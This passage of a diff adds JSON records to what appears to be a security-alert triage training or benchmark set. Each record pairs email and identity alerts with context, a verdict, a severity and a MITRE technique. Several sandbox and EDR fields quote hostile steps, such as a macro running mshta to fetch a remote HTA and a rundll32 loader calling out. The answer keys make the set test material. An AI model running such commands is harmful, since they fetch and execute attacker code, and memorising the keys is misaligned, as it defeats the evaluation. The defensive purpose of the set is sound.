+    "Monitoring: RADIUS server DEN-NPS01 (10.10.10.15) restarted for patching 08:00–08:11."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1110.003",
+   "also_techniques": [],
+   "summary": "A spray (T1110.003) is one source trying one password across many accounts; here many sources failed because the authentication server was down, and no password was even checked. Always open the raw event when a correlation looks dramatic: a parsing bug can manufacture an attack. Note it is a false positive, not benign, because no guessing happened at all."
+  },
+  {
+   "id": "gar-68",
+   "title": "CEO display name on external look-alike domain asks for urgent wire",
+   "source": "Email gateway · VIP impersonation (display name match, external sender)",
+   "category": "email",
+   "time": "2026-09-16 09:14:22",
+   "fields": {
+    "from": "\"Dana Whitfield\" <dana.whitfield@kestrel-dynamics.example.com>",
+    "to": "bpatel@kestreldynamics.com",
+    "reply_to": "dwhitfield.office@securemail.example.org",
+    "subject": "Confidential: payment needed today",
+    "body_excerpt": "\"I am in meetings with counsel all day and cannot take calls. I need a wire of $48,750 to the escrow agent before 3 PM. Reply when you can handle it and keep this between us until the announcement.\"",
+    "auth_results": "spf=pass (kestrel-dynamics.example.com) dkim=pass (kestrel-dynamics.example.com) dmarc=pass",
+    "gateway_tags": "EXTERNAL; display name matches VIP list; sender domain registered 4 days ago"
+   },
+   "context": [
+    "Dana Whitfield is Kestrel's CEO; the real address is dwhitfield@kestreldynamics.com.",
+    "Mailbox audit: bpatel replied to dwhitfield.office@securemail.example.org at 09:31: \"Yes, send me the beneficiary details.\"",
+    "Treasury system: no wire created by bpatel today."
+   ],
+   "verdict": "true_positive",
+   "severity": "medium",
+   "technique": "T1684.001",
+   "also_techniques": [],
+   "summary": "This is business email compromise by impersonation (T1684.001): the attacker poses as a trusted executive from infrastructure they own. It is not Email Spoofing (T1684.002), because nothing was forged; SPF, DKIM and DMARC pass for the attacker's own look-alike domain. There is no link or payload, so T1566.002 does not fit, and the sender is outside Kestrel, so it is not T1534. Severity is medium because the user engaged but no money has moved."
+  },
+  {
+   "id": "gar-69",
+   "title": "Link text does not match destination in trade newsletter",
+   "source": "Email gateway · Link-text / href mismatch heuristic",
+   "category": "email",
+   "time": "2026-09-16 10:02:47",
+   "fields": {
+    "from": "\"Precision Machining Weekly\" <news@pmw-news.example.org>",
+    "to": "obennett@kestreldynamics.com",
+    "subject": "This week: 5-axis toolpath tips and tooling prices",
+    "link_text": "www.pmw-news.example.org/articles/5-axis-toolpaths",
+    "link_href": "https://click.pmw-news.example.org/ls/click?upn=8kQ2v…&t=obennett",
+    "auth_results": "spf=pass dkim=pass (pmw-news.example.org) dmarc=pass",
+    "headers": "List-Unsubscribe: <https://pmw-news.example.org/unsub?u=…>; Precedence: bulk",
+    "click_log": "obennett clicked 10:05 → 302 to pmw-news.example.org/articles/5-axis-toolpaths (200, text/html)"
+   },
+   "context": [
+    "Sender history: 41 issues delivered to obennett since 2025-03; the subscription uses the work address.",
+    "URL detonation: the redirect lands on an article page; no login form, no download, domain reputation clean."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1566.002",
+   "also_techniques": [],
+   "summary": "The rule looks for spearphishing links (T1566.002) by comparing what a link says with where it goes, but legitimate marketing mail does the same thing for click tracking. No phishing happened, so this is a false positive. T1204.001 would describe a user clicking a malicious link, and this link is not malicious."
+  },
+  {
+   "id": "gar-70",
+   "title": "HTML attachment assembles a disk image in the browser",
+   "source": "Email gateway · Sandbox detonation (post-delivery verdict)",
+   "category": "email",
+   "time": "2026-09-16 08:31:09",
+   "fields": {
+    "from": "\"WorkSuite Fax\" <fax-service@efax-alerts.example.net>",
+    "to": "rkhan@kestreldynamics.com",
+    "subject": "You have a new secure fax (3 pages)",
+    "attachment": "Fax_0916_3pg.html (1.9 MB)",
+    "sandbox_static": "<script> decodes a 1.8 MB Base64 string into a Blob; a.download = \"Fax_0916.iso\"; a.click() on page load",
+    "sandbox_dynamic": "Browser saves Fax_0916.iso; image holds Fax_0916.lnk → rundll32.exe data\\fx.dll,#1 → 198.51.100.152:443",
+    "delivered": "08:03 to inbox (inline scan: text/html, no active content flagged)"
+   },
+   "context": [
+    "EDR on DEN-LT-1077 (rkhan, Logistics): msedge.exe opened Fax_0916_3pg.html from the mail attachment cache at 08:19; Fax_0916.iso written to Downloads at 08:19.",
+    "EDR: no mount of Fax_0916.iso and no rundll32.exe or .lnk execution on DEN-LT-1077.",
+    "Kestrel does not use an e-fax service."
+   ],
+   "verdict": "true_positive",
+   "severity": "medium",
+   "technique": "T1027.006",
+   "also_techniques": [],
+   "summary": "HTML smuggling (T1027.006) hides a payload inside an HTML file so it passes content filters as harmless text and is rebuilt on the endpoint. T1553.005 is what the ISO would be used for next, and T1140 describes decoding in general, but the alert caught the smuggling page itself. Severity is medium: the payload reached disk, one step further than an unopened attachment, but nothing executed."
+  },
+  {
+   "id": "gar-71",
+   "title": "Kestrel domain sent from infrastructure outside its SPF record",
+   "source": "Email gateway · Own-domain sender, SPF softfail",
+   "category": "email",
+   "time": "2026-09-16 10:00:31",
+   "fields": {
+    "from": "\"Kestrel Dynamics Events\" <events@kestreldynamics.com>",
+    "return_path": "events@kestreldynamics.com",
+    "sending_ip": "198.51.100.144 (Beaconmail sending pool)",
+    "recipients": "312 internal (staff subscribed to the customer newsletter list)",
+    "subject": "Kestrel at FabTech 2026: visit us at booth 1142",
+    "auth_results": "spf=softfail (198.51.100.144 not permitted, ~all) dkim=pass header.d=kestreldynamics.com header.s=bm2026 dmarc=pass (dkim aligned)",
+    "links": "All 6 links → https://kestreldynamics.com/events/fabtech-2026 via Beaconmail click tracking"
+   },
+   "context": [
+    "Vendor record VR-0412: Beaconmail email marketing platform, security review approved 2026-08-21, business owner Marketing.",
+    "DNS change log: DKIM selector bm2026 published on kestreldynamics.com by IT on 2026-08-28 for Beaconmail.",
+    "Change CHG-2340 \"Add Beaconmail sending range to SPF\" approved, scheduled 2026-09-20.",
+    "Marketing calendar: FabTech invitation campaign, 16 Sep 10:00."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1684.002",
+   "also_techniques": [],
+   "summary": "Authorized third-party senders (marketing platforms, ticketing and HR systems) are the most common reason own-domain spoofing rules fire. The behaviour the rule hunts, mail as Kestrel from somewhere Kestrel's SPF does not list, really happened and is authorized, so the verdict is benign true positive rather than false positive. DKIM alignment is the deciding check, because an attacker forging the From header (T1684.002) cannot produce a valid signature with Kestrel's key."
+  },
+  {
+   "id": "gar-72",
+   "title": "Known vendor asks AP to change bank details mid-thread",
+   "source": "BEC analytics · Payment-change request from known sender, anomalous session",
+   "category": "email",
+   "time": "2026-09-16 14:10:05",
+   "fields": {
+    "from": "\"Lena Ortiz\" <lortiz@harlan-fasteners.example.com>",
+    "to": "jmorales@kestreldynamics.com",
+    "subject": "RE: PO 77314 / Invoice HF-20931 remittance",
+    "thread": "15 messages since 2026-07-08; this one replies to jmorales's message of 09-15",
+    "body_excerpt": "\"Our bank account is under review, so please use the attached details for this invoice and all future payments. Updated details on letterhead attached.\"",
+    "auth_results": "spf=pass dkim=pass (harlan-fasteners.example.com) dmarc=pass",
+    "x_originating_ip": "203.0.113.212 (hosting provider); previous 60 messages from this sender: 198.51.100.36 (vendor office, Ohio)",
+    "attachment": "Harlan_Bank_Update.pdf (sandbox: clean, no active content); new beneficiary \"HF Trading Services\" at a different bank"
+   },
+   "context": [
+    "ERP audit: vendor V-1188 (Harlan Fasteners) bank details changed by jmorales at 11:02; no call-back recorded, although policy requires one to the phone number on file.",
+    "Payment run 13:00: ACH of $184,300 to the new account released.",
+    "Harlan Fasteners has been a Kestrel supplier since 2019."
+   ],
+   "verdict": "true_positive",
+   "severity": "critical",
+   "technique": "T1586.002",
+   "also_techniques": [],
+   "summary": "When authentication passes for a real partner's domain and the request arrives inside a real thread, the attacker is using the partner's compromised mailbox (T1586.002), not a registered look-alike (T1583.001) or a forged header (T1684.002). T1534 would need a Kestrel account as the sender. The money leaving is Financial Theft (T1657), worth adding to the case, and it makes this critical because a recall only works if it starts within hours."
+  },
+  {
+   "id": "gar-73",
+   "title": "Authenticator re-registration lure with a QR code and no links",
+   "source": "Email gateway · Post-delivery rescan (QR code decoded from image)",
+   "category": "email",
+   "time": "2026-09-17 10:58:40",
+   "fields": {
+    "from": "\"WorkSuite Security\" <mfa-update@worksuite-secure.example.net>",
+    "recipients": "23 (Sales, Field Service)",
+    "subject": "Required: re-register your authenticator by Friday",
+    "body": "No hyperlinks; one inline image qr_reregister.png (cid) with \"Scan with your phone camera\"",
+    "qr_decoded_url": "https://worksuite-secure.example.net/mfa/?e=<recipient, Base64>",
+    "auth_results": "spf=pass (worksuite-secure.example.net) dkim=none dmarc=none",
+    "url_verdict": "Reverse-proxy phishing kit relaying the WorkSuite sign-in page (captures the session after MFA)"
+   },
+   "context": [
+    "Real WorkSuite sign-in is login.worksuite-mail.net.",
+    "Web proxy: no Kestrel host visited the URL (phones on cellular data do not pass through the proxy).",
+    "WorkSuite sign-in log: tgarcia (Field Service) session from 203.0.113.58 at 10:41, MFA satisfied, same iPhone user agent as tgarcia's phone; mailbox opened from 203.0.113.58 at 10:44.",
+    "tgarcia normally signs in from a US mobile carrier range."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1566.002",
+   "also_techniques": [],
+   "summary": "QR-code phishing (quishing) is still a spearphishing link (T1566.002): the image is only packaging for a URL. It is not T1566.001, because the image carries no malicious code, and T1204.003 Malicious Image means a poisoned cloud or container image, not a picture in an email. Severity is high because one user's session was captured and used within minutes."
+  },
+  {
+   "id": "gar-74",
+   "title": "Inbound message from a Kestrel address failed DMARC",
+   "source": "Email gateway · Own-domain spoof (DMARC fail)",
+   "category": "email",
+   "time": "2026-09-17 09:20:14",
+   "fields": {
+    "from": "\"Aisha Grant\" <agrant@kestreldynamics.com>",
+    "sender": "members-bounces@lists.coisac.example.org",
+    "list_id": "<members.lists.coisac.example.org>",
+    "subject": "[CO-ISAC] Anyone else seeing fake WorkSuite fax lures?",
+    "received_from": "lists.coisac.example.org (192.0.2.88)",
+    "auth_results": "spf=pass smtp.mailfrom=lists.coisac.example.org (not aligned) dkim=fail (body hash mismatch) header.d=kestreldynamics.com dmarc=fail (p=none)",
+    "arc": "ARC-Authentication-Results i=1 lists.coisac.example.org: spf=pass dkim=pass header.d=kestreldynamics.com dmarc=pass",
+    "kestrel_recipients": "mreyes, agrant (list members)"
+   },
+   "context": [
+    "Kestrel is a member of CO-ISAC, a regional threat-sharing group; the list adds a \"[CO-ISAC]\" subject tag and an unsubscribe footer to every post.",
+    "agrant's Sent Items: the same message, without tag or footer, sent to the list at 09:12 from DEN-LT-1024.",
+    "The body is plain text describing the fax lure; it has no links or attachments."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1684.002",
+   "also_techniques": [],
+   "summary": "Mailing lists that modify messages are the classic DMARC false positive: authentication failed, but nobody forged anything, so Email Spoofing (T1684.002) did not happen. ARC (Authenticated Received Chain) exists to carry the original result across exactly this kind of hop. T1566.003 is phishing through third-party services such as social media, and there is no phish here at all."
+  },
+  {
+   "id": "gar-75",
+   "title": "Procurement mailbox sends sign-in link to 64 colleagues",
+   "source": "Email gateway · Internal sender, mass external link (anomaly)",
+   "category": "email",
+   "time": "2026-09-17 07:06:52",
+   "fields": {
+    "from": "\"Sam Kowalski\" <skowalski@kestreldynamics.com>",
+    "recipients": "64 internal (Procurement, Finance, Engineering), all in Bcc",
+    "subject": "Shared with you: Q4 supplier pricing review",
+    "url": "https://kestrel-docs.example.com/view/q4-pricing?id=7710",
+    "client": "WorkSuite web mail · session from 192.0.2.173",
+    "auth_results": "internal (worksuite-mail.net) dkim=pass header.d=kestreldynamics.com",
+    "sender_baseline": "6–10 internal recipients per day; has never linked this domain before",
+    "mailbox_audit": "07:07 SoftDelete of this message from Sent Items by the same session"
+   },
+   "context": [
+    "WorkSuite sign-in log: skowalski session from 192.0.2.173 (hosting provider) started 06:58, correct password, MFA approved; usual sign-in is from 10.10.20.0/24 after 07:45.",
+    "URL detonation: the page imitates the WorkSuite sign-in and posts credentials to the same host.",
+    "Proxy: 4 internal clicks; 1 POST from lnguyen (Finance)."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1534",
+   "also_techniques": [],
+   "summary": "Phishing sent from an already-compromised internal account to colleagues is Internal Spearphishing (T1534), a lateral-movement technique, because it borrows the trust of a real coworker. T1566.002 is the same lure from outside the organization, and T1586.002 describes an attacker acquiring accounts to use against other targets, not phishing inside the victim organization. Severity is high: two accounts are compromised and the campaign is spreading."
+  },
+  {
+   "id": "gar-76",
+   "title": "HR mailbox sends external link to all staff",
+   "source": "Email gateway · Internal sender, mass external link (anomaly)",
+   "category": "email",
+   "time": "2026-09-17 09:00:12",
+   "fields": {
+    "from": "\"Kestrel HR\" <mokafor@kestreldynamics.com>",
+    "recipients": "All Staff distribution list (1,140)",
+    "subject": "Open enrollment starts Monday: review your 2027 benefits",
+    "url": "https://kestrel.benefits-hub.example.com/enroll",
+    "client": "WorkSuite desktop client · DEN-LT-1088 (10.10.20.88), managed device",
+    "auth_results": "internal (worksuite-mail.net) dkim=pass header.d=kestreldynamics.com",
+    "sender_baseline": "mokafor sends to All Staff 1–2 times per month"
+   },
+   "context": [
+    "mokafor is Mira Okafor, HR Director; DEN-LT-1088 is assigned to mokafor.",
+    "kestrel.benefits-hub.example.com is the sanctioned benefits platform (vendor record VR-0217), on the URL allowlist, with sign-in through Kestrel SSO.",
+    "Internal communications calendar: \"2027 open enrollment announcement, 17 Sep 09:00, owner M. Okafor\"."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1534",
+   "also_techniques": [],
+   "summary": "Compare with the compromised Procurement mailbox: same rule, an internal account sending an external link to many colleagues, the pattern of Internal Spearphishing (T1534). Here every clue points the other way: known device, internal IP, sanctioned destination and a calendar entry. The behaviour is real and authorized, so the verdict is benign true positive."
+  },
+  {
+   "id": "gar-77",
+   "title": "Macro workbook with mshta downloader quarantined before delivery",
+   "source": "Email gateway · Sandbox verdict: malicious (pre-delivery)",
+   "category": "email",
+   "time": "2026-09-17 13:44:18",
+   "fields": {
+    "from": "\"Accounts Receivable\" <ar@northgate-supply.example.org> (first-time sender)",
+    "recipients": "6 (Accounts Payable)",
+    "subject": "Outstanding balance: statement attached",
+    "attachment": "Statement_Sept.xlsm",
+    "sandbox": "Workbook_Open → obfuscated VBA → Shell \"mshta http://198.51.100.61/s.hta\"",
+    "action": "Quarantined before delivery (0 / 6 delivered)",
+    "sender_domain_age": "2 days"
+   },
+   "context": [
+    "Message trace: no copy of the message in any Kestrel mailbox.",
+    "Quarantine: no release requests.",
+    "Northgate Supply is not in the vendor master."
+   ],
+   "verdict": "true_positive",
+   "severity": "low",
+   "technique": "T1566.001",
+   "also_techniques": [],
+   "summary": "Real phishing is a true positive even when it is blocked; the control working does not make the detection wrong. Severity follows exposure: low when quarantined, medium when delivered but unopened, high once it runs. T1204.002, T1218.005 and T1059.005 describe what would have happened if someone opened it, and nobody could, so the technique is T1566.001."
+  },
+  {
+   "id": "gar-78",
+   "title": "Shortcut inside a mounted .img attachment launched rundll32",
+   "source": "Halberd EDR + Email gateway · Correlated detection",
+   "category": "email",
+   "time": "2026-09-18 10:13:31",
+   "fields": {
+    "message": "\"Freight Desk\" <docs@freightline-notices.example.net> · \"Shipment 7741 customs documents\" · Customs_7741.img (1.2 MB)",
+    "host_user": "DEN-LT-1083 · KESTREL\\lchen",
+    "mount": "10:12:40 explorer.exe mounted Customs_7741.img as E:",
+    "process": "E:\\Customs_7741.lnk (PDF icon) → C:\\Windows\\System32\\rundll32.exe E:\\data\\inv.dat,#1",
+    "zone_identifier": "Downloads\\Customs_7741.img: ZoneId=3; E:\\Customs_7741.lnk: none; E:\\data\\inv.dat: none",
+    "smartscreen": "No prompt recorded",
+    "network": "rundll32.exe → 203.0.113.95:443 every 45 s since 10:13",
+    "rule_logic": "process launched from a mounted disk image whose files lack Zone.Identifier AND image arrived as an email attachment"
+   },
+   "context": [
+    "Gateway attachment policy blocks .iso and .vhd but not .img.",
+    "lchen (Logistics Coordinator) handles freight paperwork; Kestrel has no account with Freightline."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1553.005",
+   "also_techniques": [],
+   "summary": "Shipping payloads inside ISO, IMG or VHD containers is a Mark-of-the-Web bypass (T1553.005): the container is tagged, but its contents are not, so Office Protected View and SmartScreen never engage. There is no HTML smuggling here (T1027.006), the file was attached rather than linked (T1566.002), and the shortcut has no fake double extension (T1036.007). Severity is high because the payload is running and calling out."
+  },
+  {
+   "id": "gar-79",
+   "title": "Sign-document lure flagged: contract from e-signature service",
+   "source": "Email gateway · Credential phish heuristic (\"review and sign\")",
+   "category": "email",
+   "time": "2026-09-18 14:02:36",
+   "fields": {
+    "from": "\"Kestrel Legal via SignPoint\" <notifications@signpoint.example.com>",
+    "to": "praman@kestreldynamics.com",
+    "subject": "Please review and sign: Ardent Polymers Supply Agreement 2027",
+    "url": "https://app.signpoint.example.com/sign/env/7f3c91a2",
+    "auth_results": "spf=pass dkim=pass (signpoint.example.com) dmarc=pass",
+    "heuristic_hits": "keywords \"review and sign\", \"document\"; button-style link"
+   },
+   "context": [
+    "signpoint.example.com is Kestrel's sanctioned e-signature service (on the allowlist; Legal sends about 40 envelopes a month).",
+    "SignPoint admin audit: envelope 7f3c91a2 created 13:58 by kbrooks@kestreldynamics.com (Contracts Manager), signer praman@kestreldynamics.com.",
+    "praman is Priya Raman, CFO, who signs supply agreements over $250k."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1566.002",
+   "also_techniques": [],
+   "summary": "\"Review and sign\" lures are common phishing (T1566.002), so keyword heuristics fire on genuine e-signature mail too. The fastest proof is the service's own audit log: a real envelope created by a known colleague. Watch for the attacker version, where the link goes to a look-alike of the signing service rather than its real domain."
+  },
+  {
+   "id": "gar-80",
+   "title": "User granted mailbox access to unverified app after \"shared document\" email",
+   "source": "WorkSuite Mail audit · Consent to application (high-risk scopes)",
+   "category": "email",
+   "time": "2026-09-18 10:25:47",
+   "fields": {
+    "user": "mgallo@kestreldynamics.com",
+    "operation": "Consent to application · \"DocView Pro\" · publisher unverified · registered in an external tenant 3 days ago",
+    "scopes": "Mail.ReadWrite, Files.Read.All, offline_access",
+    "preceding_email": "10:19 \"WorkSuite Docs\" <noreply@docs-share.example.org> · \"FY27 budget draft shared with you\"",
+    "clicked_url": "https://login.worksuite-mail.net/oauth2/authorize?client_id=9b1e44d0&scope=Mail.ReadWrite+Files.Read.All+offline_access&redirect_uri=https://docview-pro.example.org/cb",
+    "app_activity": "Since 10:23: 2,140 mailbox API reads by app 9b1e44d0 from 203.0.113.30",
+    "signin_log": "No sign-in for mgallo from 203.0.113.30; no password or MFA change"
+   },
+   "context": [
+    "mgallo is Marco Gallo, Controller (Finance).",
+    "The gateway URL check passed the link because its host is the real WorkSuite sign-in domain.",
+    "Kestrel lets users consent to apps that request mail access (admin consent workflow not enabled)."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1528",
+   "also_techniques": [],
+   "summary": "Consent phishing tricks a user into handing a malicious app an access token, which is Steal Application Access Token (T1528); reading mail with that token afterwards is follow-on collection to note in the case. It is not T1078.004, because the attacker never used the account's password, and not T1098.002, which grants another account delegate rights to a mailbox. Because the lure uses the real sign-in page, URL reputation checks pass; the consent audit is where it shows."
+  },
+  {
+   "id": "gar-81",
+   "title": "Password-protected archive from background-screening vendor",
+   "source": "Email gateway · Encrypted archive from external sender (content not inspectable)",
+   "category": "email",
+   "time": "2026-09-18 11:16:03",
+   "fields": {
+    "from": "\"ClearCheck Screening\" <reports@clearcheck-screening.example.net>",
+    "to": "lpark@kestreldynamics.com",
+    "subject": "[Secure] Background report: candidate ref KD-2026-0418",
+    "attachment": "KD-2026-0418_report.zip (AES-256 encrypted)",
+    "archive_listing": "1 file: KD-2026-0418_report.pdf (412 KB)",
+    "body_excerpt": "\"The password for this report has been sent to you by text message, as agreed.\"",
+    "auth_results": "spf=pass dkim=pass (clearcheck-screening.example.net) dmarc=pass",
+    "sender_history": "212 messages to Talent Acquisition since 2024-11, same format"
+   },
+   "context": [
+    "Vendor record VR-0388: ClearCheck background screening; the contract requires reports to be sent encrypted, with the password delivered by SMS.",
+    "HRIS: screening for requisition KD-2026-0418 ordered by lpark (Talent Acquisition) on 2026-09-12.",
+    "EDR on lpark's laptop: archive extracted at 11:24, PDF opened in the PDF reader, no child processes."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1027.013",
+   "also_techniques": [],
+   "summary": "Attackers encrypt attachments to blind gateway scanning (T1027.013), so the rule is right to look; here the encryption is authorized and expected, which makes it a benign true positive. Compare with the invoice zip that hid a shortcut file: first-time sender, password in the body, unexpected request. T1140 is decoding on the host and T1027.006 hides payloads inside HTML, neither of which is the behaviour flagged."
+  },
+  {
+   "id": "gar-82",
+   "title": "Payroll mailbox received direct-deposit change from a forged employee address",
+   "source": "Email gateway · Own-domain spoof (DMARC fail, policy p=none)",
+   "category": "email",
+   "time": "2026-09-18 11:38:57",
+   "fields": {
+    "from": "\"Jordan Lee\" <jlee@kestreldynamics.com>",
+    "reply_to": "jordan.lee.home@freemail.example.net",
+    "to": "payroll@kestreldynamics.com",
+    "return_path": "bounce@mx7.bulk-relay.example.org",
+    "received_from": "198.51.100.201 (not a WorkSuite Mail server)",
+    "auth_results": "spf=pass smtp.mailfrom=bulk-relay.example.org (not aligned) dkim=none dmarc=fail (p=none) header.from=kestreldynamics.com",
+    "subject": "Direct deposit update before next payroll",
+    "body_excerpt": "\"I switched banks. Please move my direct deposit to the account below before Friday. I'm travelling, so email is best.\""
+   },
+   "context": [
+    "Jordan Lee (Engineering) has no matching message in Sent Items and badged into the Denver office at 08:02.",
+    "Payroll specialist hsato reported the message with the phish button at 11:40; PayStream shows no change to Jordan Lee's deposit details.",
+    "Kestrel's DMARC record is still p=none, so failing mail is delivered."
+   ],
+   "verdict": "true_positive",
+   "severity": "low",
+   "technique": "T1684.002",
+   "also_techniques": [],
+   "summary": "Forging the From header of the victim's own domain is Email Spoofing (T1684.002); DMARC exists to stop exactly this, but a p=none policy only reports. It is not T1586.002 or T1534, because no mailbox was compromised, and not T1583.001, because the attacker registered no look-alike domain. Severity is low because it was reported before anyone acted; recommend moving DMARC to quarantine or reject."
+  },
+  {
+   "id": "gar-83",
+   "title": "Sandbox flags vendor driver installer as malicious",
+   "source": "Email gateway · Sandbox verdict: malicious (behaviour score 82/100)",
+   "category": "email",
+   "time": "2026-09-18 15:27:12",
+   "fields": {
+    "from": "\"Vantor Metrology Support\" <support@vantor-metrology.example.com>",
+    "to": "obennett@kestreldynamics.com",
+    "subject": "RE: Case 55120: updated probe driver",
+    "attachment": "VantorProbe_4.2.1.zip → VantorProbe_4.2.1.msi",
+    "sandbox_behaviours": "Installs kernel driver service vprobe; writes HKLM Run value \"VantorTray\"; adds inbound firewall rule",
+    "signature": "Authenticode valid · signer \"Vantor Metrology Inc.\" · trusted chain · timestamped",
+    "sha256": "e3a1…9c07, matches the hash listed for 4.2.1 on support.vantor-metrology.example.com",
+    "auth_results": "spf=pass dkim=pass (vantor-metrology.example.com) dmarc=pass"
+   },
+   "context": [
+    "Quoted thread: obennett opened case 55120 on 09-14 asking for a driver fix for the CMM probe; the vendor replied from its ticketing system.",
+    "Multi-engine scan: 0 / 62 detections.",
+    "IT software catalog: \"Vantor Probe Driver\" is approved for CAD and Quality workstations; IT ticket REQ-9921 asks to install 4.2.1 on DEN-WS-2011."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1566.001",
+   "also_techniques": [],
+   "summary": "Behavioural sandboxes score actions, and legitimate installers do many of the same things malware does. The rule hunts malicious attachments (T1566.001) and this one is not malicious, so the verdict is false positive. The Run value would only matter as persistence (T1547.001) if the program were hostile, and T1036.001 applies to an invalid or copied signature, not a valid one."
+  },
+  {
+   "id": "gar-84",
+   "title": "Burst of RC4 service ticket requests from one user",
+   "source": "Windows Security · Event ID 4769 (Kerberos service ticket requested)",
+   "category": "identity",
+   "time": "2026-11-04 10:03:51",
+   "fields": {
+    "Computer": "DEN-DC01.kestrel.local",
+    "TargetUserName": "lnguyen@KESTREL.LOCAL",
+    "IpAddress": "::ffff:10.10.20.88",
+    "ServiceName": "34 distinct service accounts (svc_sql01, svc_sqlreport, svc_web, svc_sharepoint, svc_mesgw, …)",
+    "TicketEncryptionType": "0x17 (RC4-HMAC) on all 34",
+    "TicketOptions": "0x40810000",
+    "Status": "0x0 (success) on all 34",
+    "window": "34 requests in 48 s"
+   },
+   "context": [
+    "lnguyen is a Marketing Coordinator on DEN-LT-1088 (10.10.20.88). Baseline: 3 to 6 service tickets a day, all AES (0x12).",
+    "Every service account in the list supports AES; RC4 is still allowed domain-wide for two legacy systems.",
+    "Halberd EDR on DEN-LT-1088 at 10:03:40: powershell.exe ran an LDAP query for (servicePrincipalName=*)."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1558.003",
+   "also_techniques": [],
+   "summary": "Kerberoasting (T1558.003): any domain user may request a ticket for any SPN, and part of it is encrypted with the service account's password hash, so it can be cracked offline without touching the account. AS-REP roasting (T1558.004) targets accounts without pre-authentication and shows up as 4768, not 4769. Pass the Ticket (T1550.003) reuses a stolen ticket to log on; nothing here is being reused yet, only harvested."
+  },
+  {
+   "id": "gar-85",
+   "title": "Account locked out repeatedly, dozens of failed logons",
+   "source": "Windows Security · Event ID 4740 (Account locked out)",
+   "category": "identity",
+   "time": "2026-11-10 10:05:12",
+   "fields": {
+    "Computer": "DEN-DC01.kestrel.local",
+    "TargetUserName": "obennett",
+    "CallerComputerName": "DEN-WS-2011",
+    "lockouts": "4 in 60 min (policy: 10 bad attempts, 15 min lockout)",
+    "failures": "40 × 4625 on DEN-FS02 · LogonType 3 · Status 0xC000006D, SubStatus 0xC000006A (wrong password) · WorkstationName DEN-WS-2011",
+    "target share": "\\\\DEN-FS02\\CAD-Archive",
+    "pwdLastSet": "2026-11-10 08:58"
+   },
+   "context": [
+    "obennett changed the domain password at 08:58 today through the self-service portal.",
+    "DEN-WS-2011 (obennett's CAD workstation) has a persistent mapped drive P: → \\\\DEN-FS02\\CAD-Archive saved with explicit credentials in Credential Manager.",
+    "No failed logons for obennett from any other host. The interactive logon on DEN-WS-2011 at 09:04 succeeded with the new password."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1110.001",
+   "also_techniques": [],
+   "summary": "The rule hunts password guessing (T1110.001), but nobody was guessing: one machine kept replaying a stale password. Lockout storms right after a password change are nearly always saved credentials in a mapped drive, phone mail profile, scheduled task or service. Check pwdLastSet and the caller computer before anything else; a real brute force comes from hosts that are not the user's own."
+  },
+  {
+   "id": "gar-86",
+   "title": "CloudTrail logging stopped in production account",
+   "source": "AWS CloudTrail · Management event",
+   "category": "identity",
+   "time": "2026-11-09 03:27:41",
+   "fields": {
+    "eventSource": "cloudtrail",
+    "eventName": "StopLogging",
+    "awsRegion": "us-west-2",
+    "recipientAccountId": "418273950261 (kd-prod)",
+    "userIdentity": "IAMUser · arn:aws:iam::418273950261:user/ci-deploy · accessKeyId AKIA4KD7EXAMPLE3QZT",
+    "requestParameters": "{\"name\": \"arn:aws:cloudtrail:us-west-2:418273950261:trail/kd-prod-audit\"}",
+    "sourceIPAddress": "203.0.113.58",
+    "userAgent": "aws-cli/2.15.30 Python/3.11.8 Linux/6.6.15-amd64 exe/x86_64.kali.2024"
+   },
+   "context": [
+    "ci-deploy is used only by the build pipeline, whose runners reach AWS through the NAT address 198.51.100.40.",
+    "Earlier calls from the same key and IP: GetCallerIdentity 03:21, ListBuckets 03:22, DescribeTrails 03:26.",
+    "No change ticket touches the audit trail."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1685.002",
+   "also_techniques": [],
+   "summary": "Turning off cloud audit logging is T1685.002 Disable or Modify Cloud Log (older content calls it T1562.008). DeleteTrail, UpdateTrail to a bucket the attacker owns and PutEventSelectors that drop management events belong here too. T1685.001 is the Windows event log and T1686.001 is cloud firewall rules. Event history keeps 90 days of management events even while a trail is stopped, so the attacker's next moves are not lost."
+  },
+  {
+   "id": "gar-87",
+   "title": "User added to Domain Admins",
+   "source": "Windows Security · Event ID 4728 (Member added to security-enabled global group)",
+   "category": "identity",
+   "time": "2026-11-03 09:14:22",
+   "fields": {
+    "Computer": "DEN-DC01.kestrel.local",
+    "SubjectUserName": "mreyes-adm",
+    "MemberName": "CN=talvarez-adm,OU=Tier0 Admins,DC=kestrel,DC=local",
+    "TargetUserName": "Domain Admins",
+    "TargetSid": "S-1-5-21-3841207795-2217718431-1029473350-512",
+    "Related 4624": "mreyes-adm, Logon Type 10 from DEN-PAW01 (Tier 0 admin workstation)"
+   },
+   "context": [
+    "Change CHG-2417, approved by the CISO 2026-10-30: \"Onboard talvarez (new Senior Systems Administrator): create talvarez-adm in Tier0 Admins and add to Domain Admins.\" Implementer: mreyes.",
+    "HR: talvarez started 2026-11-02. Event 4720 at 09:11 shows talvarez-adm created by mreyes-adm."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1098.007",
+   "also_techniques": [],
+   "summary": "Adding an account to a privileged group is T1098.007 Additional Local or Domain Groups, a favourite way for attackers to keep admin rights. It fired correctly and is authorized, which the approved ticket proves. Creating the account (the 4720) would be T1136.002, a separate event. Domain Admins changes should always alert, because the rare unexpected one is what matters."
+  },
+  {
+   "id": "gar-88",
+   "title": "Directory replication rights used from a workstation",
+   "source": "Windows Security · Event ID 4662 (An operation was performed on an object)",
